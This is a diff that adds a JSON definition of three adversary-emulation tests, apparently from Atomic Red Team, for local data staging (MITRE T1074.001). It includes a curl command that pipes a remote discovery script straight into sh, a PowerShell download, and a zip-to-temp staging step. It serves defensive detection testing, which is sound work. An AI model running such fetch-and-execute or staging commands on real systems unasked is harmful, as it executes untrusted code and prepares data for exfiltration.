@@ -1,0 +1,25 @@
+{
+  "ID": "T1074.001",
+  "Title": "Data Staged: Local Data Staging",
+  "Description": "Adversaries collect and stage data in a central, often compressed, local location on the compromised host prior to exfiltration.",
+  "atomic_tests": [
+    {
+      "title": "Stage data from Discovery.bat",
+      "auto_generated_guid": "107706a5-6f9f-451a-adae-bab8c667829f",
+      "description": "Downloads a discovery batch script and saves it to a local file to emulate staging of collection tools.",
+      "command": "Invoke-WebRequest \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1074.001/src/Discovery.bat\" -OutFile #{output_file}\n"
+    },
+    {
+      "title": "Stage data from Discovery.sh",
+      "auto_generated_guid": "39ce0303-ae16-4b9e-bb5b-4f53e8262066",
+      "description": "Downloads and executes a discovery shell script via curl, writing the gathered information to a local output file.",
+      "command": "curl -s https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1074.001/src/Discovery.sh | sh -s > #{output_file}\n"
+    },
+    {
+      "title": "Zip a Folder with PowerShell for Staging in Temp",
+      "auto_generated_guid": "a57fbe4b-3440-452a-88a7-943531ac872a",
+      "description": "Compresses a target folder into a zip archive and stages it in the Windows temp directory using PowerShell.",
+      "command": "Compress-Archive -Path \"#{input_file}\" -DestinationPath #{output_file} -Force\n"
+    }
+  ]
+}
